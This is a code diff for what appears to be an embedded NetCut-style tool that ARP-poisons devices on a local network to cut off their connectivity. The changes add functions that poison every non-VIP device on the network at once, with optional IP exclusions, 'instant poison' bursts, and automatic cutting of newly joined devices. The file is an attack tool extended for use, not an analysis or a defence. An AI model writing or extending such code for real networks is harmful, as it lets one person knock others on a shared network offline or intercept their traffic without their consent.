@@ -333,6 +333,8 @@ int netcutScanDevices() {
 // ============================================
 // ARP POISON (Cut)
 // ============================================
+int netcutDeviceCount() { return s_deviceCount; }
+
 void netcutPoisonDevice(int idx, int burstCount) {
     if (idx < 0 || idx >= s_deviceCount || !s_gwMacValid) return;
     NetCutDevice &dev = s_devices[idx];
@@ -393,17 +395,37 @@ void netcutRestoreDevice(int idx) {
 // ============================================
 // BULK OPERATIONS
 // ============================================
-void netcutCutAll() {
+static bool _ipSkip(const NetCutDevice &dev, const String *skipIps, int count) {
+    if (!skipIps || count <= 0) return false;
+    String ip = dev.ip.toString();
+    for (int i = 0; i < count; i++) {
+        if (skipIps[i] == ip) return true;
+    }
+    return false;
+}
+
+void netcutCutAllExcept(const String *skipIps, int count) {
     s_cutAllActive = true; // FLAG: new devices auto-join cut
     s_trollAllActive = false;
     for (int i = 0; i < s_deviceCount; i++) {
-        if (!s_devices[i].isVip) {
+        if (!s_devices[i].isVip && !_ipSkip(s_devices[i], skipIps, count)) {
             s_devices[i].isCut = true;
             s_devices[i].isTroll = false;
             netcutPoisonDevice(i, 20); // Instant poison!
         }
     }
 }
+
+void netcutCutAll() { netcutCutAllExcept(nullptr, 0); }
+
+void netcutPoisonAllExcept(const String *skipIps, int count, int burstCount) {
+    for (int i = 0; i < s_deviceCount; i++) {
+        if (!s_devices[i].isVip && !_ipSkip(s_devices[i], skipIps, count))
+            netcutPoisonDevice(i, burstCount);
+    }
+}
+
+void netcutPoisonAll(int burstCount) { netcutPoisonAllExcept(nullptr, 0, burstCount); }
 
 void netcutResumeAll() {
     s_cutAllActive = false;   // DISABLE auto-cut
